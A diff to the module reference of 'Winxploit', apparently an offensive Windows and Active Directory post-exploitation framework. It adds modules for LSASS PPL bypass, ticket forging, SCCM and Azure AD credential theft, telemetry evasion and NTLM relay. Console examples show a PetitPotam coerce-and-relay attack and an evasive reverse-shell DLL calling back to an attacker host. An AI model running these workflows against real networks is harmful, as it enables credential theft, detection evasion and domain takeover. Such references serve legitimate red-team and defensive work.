@@ -7,7 +7,7 @@ title: Module Reference
 
 [Back to Home](./)
 
-Winxploit ships with over 150 modules organized into 8 categories. Each module follows a consistent interface: select with `use`, configure with `set`, check with `check`, and execute with `run`.
+Winxploit ships with over 160 modules organized into 10 categories. Each module follows a consistent interface: select with `use`, configure with `set`, check with `check`, and execute with `run`.
 
 ---
 
@@ -16,12 +16,14 @@ Winxploit ships with over 150 modules organized into 8 categories. Each module f
 | Category | Count | Description |
 |---|---|---|
 | [Recon](#recon) | 9 | System enumeration and reconnaissance |
-| [Escalation](#escalation) | 32 | Privilege escalation techniques |
-| [Credential Harvesting](#credential-harvesting) | 19 | Credential extraction and dumping |
-| [Active Directory](#active-directory) | 21+ | AD-specific attacks (ADCS, ACLs, delegation) |
+| [Escalation](#escalation) | 35 | Privilege escalation techniques |
+| [Credential Harvesting](#credential-harvesting) | 22 | Credential extraction and dumping |
+| [Active Directory](#active-directory) | 34+ | AD-specific attacks (ADCS, ACLs, delegation, SCCM, Azure AD) |
 | [Lateral Movement](#lateral-movement) | 12 | Moving between systems |
-| [Evasion](#evasion) | 8 | Security control bypass |
+| [Evasion](#evasion) | 9 | Security control bypass |
 | [Persistence](#persistence) | 14 | Maintaining access |
+| [Relay](#relay) | 3 | NTLM relay and hash capture |
+| [Payload](#payload) | 1 | Payload generation and encoding |
 | [Auxiliary](#auxiliary) | 5 | Supporting tools and utilities |
 
 ---
@@ -160,6 +162,19 @@ The Potato family of exploits abuse the `SeImpersonatePrivilege` or `SeAssignPri
 | 37 | `escalation/kernel/byovd` | Bring Your Own Vulnerable Driver for kernel exploitation | LOUD |
 | 38 | `escalation/kernel/runner` | Execute known kernel exploits (CVE-based) | LOUD |
 
+### PPL Bypass
+
+| # | Module Path | Description | OPSEC |
+|---|---|---|---|
+| 39 | `escalation/ppl/ppl_bypass` | Bypass Protected Process Light (PPL) for LSASS access | HIGH |
+| 40 | `escalation/ppl/ppl_dump` | Dump PPL-protected LSASS process memory | HIGH |
+
+### Token Manipulation
+
+| # | Module Path | Description | OPSEC |
+|---|---|---|---|
+| 41 | `escalation/token/native_token` | Native Windows API token manipulation for privilege escalation | MEDIUM |
+
 ### Usage Example
 
 ```bash
@@ -205,6 +220,7 @@ Credential harvesting modules extract passwords, hashes, tickets, and other auth
 |---|---|---|---|
 | 6 | `credential/hive/sam_dump` | Dump SAM, SYSTEM, and SECURITY registry hives | MEDIUM |
 | 7 | `credential/hive/dpapi` | Decrypt DPAPI-protected credentials (master keys, blobs) | LOW |
+| 8 | `credential/hive/dpapi_ng` | Decrypt DPAPI-NG (CNG DPAPI) protected secrets and certificates | LOW |
 
 ### Kerberos
 
@@ -214,6 +230,7 @@ Credential harvesting modules extract passwords, hashes, tickets, and other auth
 | 9 | `credential/kerberos/asreproast` | Extract AS-REP hashes for accounts without pre-auth | LOW |
 | 10 | `credential/kerberos/dcsync` | Replicate domain credentials via MS-DRSR (DCSync) | HIGH |
 | 11 | `credential/kerberos/ticket_extract` | Extract Kerberos tickets from memory | MEDIUM |
+| 12 | `credential/kerberos/diamond_ticket` | Forge Diamond/Sapphire tickets using legitimate KDC TGT modification | LOW |
 
 ### File-Based Credentials
 
@@ -306,6 +323,28 @@ Active Directory modules target domain-specific attack vectors including ADCS ab
 | 21 | `ad/shadow_credentials` | Add shadow credentials to a target for PKINIT auth | MEDIUM |
 | 22 | `ad/coercion` | Coerce NTLM authentication via MS-EFSR, MS-RPRN, PetitPotam | MEDIUM |
 
+### SCCM (System Center Configuration Manager)
+
+| # | Module Path | Description | OPSEC |
+|---|---|---|---|
+| 23 | `ad/sccm/sccm_enum` | Enumerate SCCM site servers, distribution points, and configuration | LOW |
+| 24 | `ad/sccm/sccm_naa` | Extract Network Access Account (NAA) credentials from SCCM | MEDIUM |
+| 25 | `ad/sccm/sccm_push` | Abuse SCCM client push installation for credential capture | HIGH |
+| 26 | `ad/sccm/sccm_cmpivot` | Execute CMPivot queries on SCCM-managed clients | MEDIUM |
+| 27 | `ad/sccm/sccm_deploy` | Deploy applications or scripts via SCCM for code execution | HIGH |
+| 28 | `ad/sccm/sccm_takeover` | Full SCCM site takeover via admin role abuse or hierarchy takeover | LOUD |
+
+### Azure AD Hybrid
+
+| # | Module Path | Description | OPSEC |
+|---|---|---|---|
+| 29 | `ad/azure/aad_enum` | Enumerate Azure AD Connect, sync accounts, and hybrid configuration | LOW |
+| 30 | `ad/azure/prt_theft` | Steal Primary Refresh Token (PRT) for Azure AD SSO abuse | MEDIUM |
+| 31 | `ad/azure/aad_connect` | Extract Azure AD Connect sync credentials (MSOL account) | MEDIUM |
+| 32 | `ad/azure/seamless_sso` | Abuse Azure AD Seamless SSO computer account for silver ticket | LOW |
+| 33 | `ad/azure/managed_identity` | Abuse Azure Managed Identity tokens from hybrid-joined machines | LOW |
+| 34 | `ad/azure/prt_cookie` | Generate PRT cookie for browser-based Azure AD access | MEDIUM |
+
 ### Usage Example
 
 ```bash
@@ -381,6 +420,7 @@ Evasion modules bypass or disable security controls on the target system to allo
 | 6 | `evasion/sysmon_evasion` | Evade Sysmon logging via config manipulation or driver unload | HIGH |
 | 7 | `evasion/logging_evasion` | Disable Script Block Logging, Module Logging, Transcription | MEDIUM |
 | 8 | `evasion/ppid_spoofing` | Spoof parent process ID to evade behavioral detection | MEDIUM |
+| 9 | `evasion/etw_ti` | Bypass ETW Threat Intelligence provider to evade kernel-level telemetry | HIGH |
 
 ### Usage Example
 
@@ -480,6 +520,62 @@ winxploit > jobs
 # When complete, cracked passwords are auto-added to creds store
 [+] Cracked: CORP\svc_sql:Sqlp@ss2024
 [+] 1 new credential(s) added to store.
+```
+
+---
+
+## Relay
+
+Relay modules provide NTLM relay capabilities, hash capture, and coordinated coercion-to-relay attack flows.
+
+| # | Module Path | Description | OPSEC |
+|---|---|---|---|
+| 1 | `relay/relay_server` | Multi-protocol NTLM relay server (HTTP, SMB, LDAP, MSSQL targets) | HIGH |
+| 2 | `relay/coerce_and_relay` | Orchestrate coercion + relay in a single command (PetitPotam, PrinterBug, etc.) | HIGH |
+| 3 | `relay/hash_capture` | Capture NTLM hashes via SMB/HTTP listener for offline cracking | MEDIUM |
+
+### Usage Example
+
+```bash
+winxploit > use relay/coerce_and_relay
+winxploit relay(coerce_and_relay) > set SESSION 1
+winxploit relay(coerce_and_relay) > set LISTENER_HOST 10.10.14.5
+winxploit relay(coerce_and_relay) > set COERCE_TARGET 10.10.10.10
+winxploit relay(coerce_and_relay) > set COERCE_METHOD petitpotam
+winxploit relay(coerce_and_relay) > set RELAY_TARGET ldap://10.10.10.10
+winxploit relay(coerce_and_relay) > run
+
+[*] Starting relay server on 10.10.14.5...
+[*] Coercing 10.10.10.10 via PetitPotam (MS-EFSR)...
+[*] Incoming NTLM auth from DC01$
+[*] Relaying to ldap://10.10.10.10...
+[+] Relay successful! RBCD delegation configured.
+```
+
+---
+
+## Payload
+
+Payload modules handle payload generation, encoding, and delivery for use with other modules.
+
+| # | Module Path | Description | OPSEC |
+|---|---|---|---|
+| 1 | `payload/payload_factory` | Generate payloads in multiple formats (EXE, DLL, PS1, shellcode) with encoding and evasion options | MEDIUM |
+
+### Usage Example
+
+```bash
+winxploit > use payload/payload_factory
+winxploit payload(payload_factory) > set FORMAT dll
+winxploit payload(payload_factory) > set PAYLOAD reverse_shell
+winxploit payload(payload_factory) > set LHOST 10.10.14.5
+winxploit payload(payload_factory) > set LPORT 443
+winxploit payload(payload_factory) > set EVASION true
+winxploit payload(payload_factory) > run
+
+[*] Generating DLL payload...
+[*] Applying evasion techniques (AMSI bypass, ETW patch)...
+[+] Payload written to: loot/payload_443.dll (12.8 KB)
 ```
 
 ---
